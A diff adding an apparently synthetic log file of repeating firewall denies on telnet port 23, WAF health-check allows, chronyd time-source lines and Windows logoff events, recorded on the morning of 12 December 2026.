@@ -1,0 +1,256 @@
+2026-12-12T08:00:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.10 DST=10.10.1.5 PROTO=TCP SPT=40000 DPT=23
+2026-12-12T08:00:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:00:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:00:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:01:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.11 DST=10.10.1.5 PROTO=TCP SPT=40001 DPT=23
+2026-12-12T08:01:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:01:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:01:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:02:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.12 DST=10.10.1.5 PROTO=TCP SPT=40002 DPT=23
+2026-12-12T08:02:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:02:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:02:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:03:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.13 DST=10.10.1.5 PROTO=TCP SPT=40003 DPT=23
+2026-12-12T08:03:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:03:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:03:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:04:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.14 DST=10.10.1.5 PROTO=TCP SPT=40004 DPT=23
+2026-12-12T08:04:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:04:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:04:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:05:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.15 DST=10.10.1.5 PROTO=TCP SPT=40005 DPT=23
+2026-12-12T08:05:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:05:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:05:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:06:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.16 DST=10.10.1.5 PROTO=TCP SPT=40006 DPT=23
+2026-12-12T08:06:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:06:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:06:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:07:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.17 DST=10.10.1.5 PROTO=TCP SPT=40007 DPT=23
+2026-12-12T08:07:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:07:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:07:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:08:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.18 DST=10.10.1.5 PROTO=TCP SPT=40008 DPT=23
+2026-12-12T08:08:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:08:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:08:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:09:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.19 DST=10.10.1.5 PROTO=TCP SPT=40009 DPT=23
+2026-12-12T08:09:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:09:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:09:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:10:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.20 DST=10.10.1.5 PROTO=TCP SPT=40010 DPT=23
+2026-12-12T08:10:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:10:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:10:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:11:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.21 DST=10.10.1.5 PROTO=TCP SPT=40011 DPT=23
+2026-12-12T08:11:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:11:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:11:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:12:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.22 DST=10.10.1.5 PROTO=TCP SPT=40012 DPT=23
+2026-12-12T08:12:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:12:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:12:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:13:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.23 DST=10.10.1.5 PROTO=TCP SPT=40013 DPT=23
+2026-12-12T08:13:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:13:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:13:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:14:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.24 DST=10.10.1.5 PROTO=TCP SPT=40014 DPT=23
+2026-12-12T08:14:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:14:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:14:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:15:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.10 DST=10.10.1.5 PROTO=TCP SPT=40015 DPT=23
+2026-12-12T08:15:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:15:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:15:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:16:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.11 DST=10.10.1.5 PROTO=TCP SPT=40016 DPT=23
+2026-12-12T08:16:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:16:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:16:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:17:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.12 DST=10.10.1.5 PROTO=TCP SPT=40017 DPT=23
+2026-12-12T08:17:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:17:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:17:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:18:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.13 DST=10.10.1.5 PROTO=TCP SPT=40018 DPT=23
+2026-12-12T08:18:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:18:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:18:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:19:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.14 DST=10.10.1.5 PROTO=TCP SPT=40019 DPT=23
+2026-12-12T08:19:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:19:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:19:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:20:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.15 DST=10.10.1.5 PROTO=TCP SPT=40020 DPT=23
+2026-12-12T08:20:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:20:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:20:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:21:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.16 DST=10.10.1.5 PROTO=TCP SPT=40021 DPT=23
+2026-12-12T08:21:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:21:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:21:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:22:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.17 DST=10.10.1.5 PROTO=TCP SPT=40022 DPT=23
+2026-12-12T08:22:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:22:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:22:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:23:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.18 DST=10.10.1.5 PROTO=TCP SPT=40023 DPT=23
+2026-12-12T08:23:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:23:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:23:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:24:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.19 DST=10.10.1.5 PROTO=TCP SPT=40024 DPT=23
+2026-12-12T08:24:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:24:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:24:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:25:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.20 DST=10.10.1.5 PROTO=TCP SPT=40025 DPT=23
+2026-12-12T08:25:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:25:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:25:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:26:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.21 DST=10.10.1.5 PROTO=TCP SPT=40026 DPT=23
+2026-12-12T08:26:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:26:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:26:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:27:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.22 DST=10.10.1.5 PROTO=TCP SPT=40027 DPT=23
+2026-12-12T08:27:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:27:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:27:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:28:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.23 DST=10.10.1.5 PROTO=TCP SPT=40028 DPT=23
+2026-12-12T08:28:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:28:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:28:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:29:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.24 DST=10.10.1.5 PROTO=TCP SPT=40029 DPT=23
+2026-12-12T08:29:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:29:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:29:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:30:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.10 DST=10.10.1.5 PROTO=TCP SPT=40030 DPT=23
+2026-12-12T08:30:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:30:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:30:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:31:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.11 DST=10.10.1.5 PROTO=TCP SPT=40031 DPT=23
+2026-12-12T08:31:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:31:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:31:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:32:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.12 DST=10.10.1.5 PROTO=TCP SPT=40032 DPT=23
+2026-12-12T08:32:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:32:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:32:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:33:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.13 DST=10.10.1.5 PROTO=TCP SPT=40033 DPT=23
+2026-12-12T08:33:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:33:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:33:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:34:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.14 DST=10.10.1.5 PROTO=TCP SPT=40034 DPT=23
+2026-12-12T08:34:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:34:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:34:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:35:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.15 DST=10.10.1.5 PROTO=TCP SPT=40035 DPT=23
+2026-12-12T08:35:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:35:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:35:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:36:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.16 DST=10.10.1.5 PROTO=TCP SPT=40036 DPT=23
+2026-12-12T08:36:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:36:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:36:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:37:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.17 DST=10.10.1.5 PROTO=TCP SPT=40037 DPT=23
+2026-12-12T08:37:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:37:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:37:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:38:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.18 DST=10.10.1.5 PROTO=TCP SPT=40038 DPT=23
+2026-12-12T08:38:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:38:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:38:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:39:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.19 DST=10.10.1.5 PROTO=TCP SPT=40039 DPT=23
+2026-12-12T08:39:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:39:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:39:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:40:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.20 DST=10.10.1.5 PROTO=TCP SPT=40040 DPT=23
+2026-12-12T08:40:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:40:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:40:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:41:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.21 DST=10.10.1.5 PROTO=TCP SPT=40041 DPT=23
+2026-12-12T08:41:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:41:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:41:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:42:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.22 DST=10.10.1.5 PROTO=TCP SPT=40042 DPT=23
+2026-12-12T08:42:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:42:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:42:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:43:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.23 DST=10.10.1.5 PROTO=TCP SPT=40043 DPT=23
+2026-12-12T08:43:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:43:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:43:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:44:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.24 DST=10.10.1.5 PROTO=TCP SPT=40044 DPT=23
+2026-12-12T08:44:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:44:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:44:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:45:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.10 DST=10.10.1.5 PROTO=TCP SPT=40045 DPT=23
+2026-12-12T08:45:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:45:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:45:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:46:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.11 DST=10.10.1.5 PROTO=TCP SPT=40046 DPT=23
+2026-12-12T08:46:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:46:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:46:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:47:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.12 DST=10.10.1.5 PROTO=TCP SPT=40047 DPT=23
+2026-12-12T08:47:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:47:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:47:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:48:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.13 DST=10.10.1.5 PROTO=TCP SPT=40048 DPT=23
+2026-12-12T08:48:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:48:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:48:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:49:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.14 DST=10.10.1.5 PROTO=TCP SPT=40049 DPT=23
+2026-12-12T08:49:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:49:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:49:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:50:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.15 DST=10.10.1.5 PROTO=TCP SPT=40050 DPT=23
+2026-12-12T08:50:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:50:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:50:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:51:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.16 DST=10.10.1.5 PROTO=TCP SPT=40051 DPT=23
+2026-12-12T08:51:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:51:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:51:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:52:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.17 DST=10.10.1.5 PROTO=TCP SPT=40052 DPT=23
+2026-12-12T08:52:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.1 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:52:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:52:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:53:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.18 DST=10.10.1.5 PROTO=TCP SPT=40053 DPT=23
+2026-12-12T08:53:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.2 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:53:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:53:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:54:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.19 DST=10.10.1.5 PROTO=TCP SPT=40054 DPT=23
+2026-12-12T08:54:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.3 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
+2026-12-12T08:54:25Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-12T08:54:40Z","Computer":"APP-01.kness.local","EventID":4634,"TargetUserName":"APP-01$","LogonType":3}
+2026-12-12T08:55:03Z fw-edge01 kernel: DENY IN=eth0 SRC=198.51.100.20 DST=10.10.1.5 PROTO=TCP SPT=40055 DPT=23
+2026-12-12T08:55:12Z waf-01 nginx: action=ALLOW src_ip=10.0.5.4 dst_ip=10.10.2.20 dst_port=443 uri=/healthz status=200
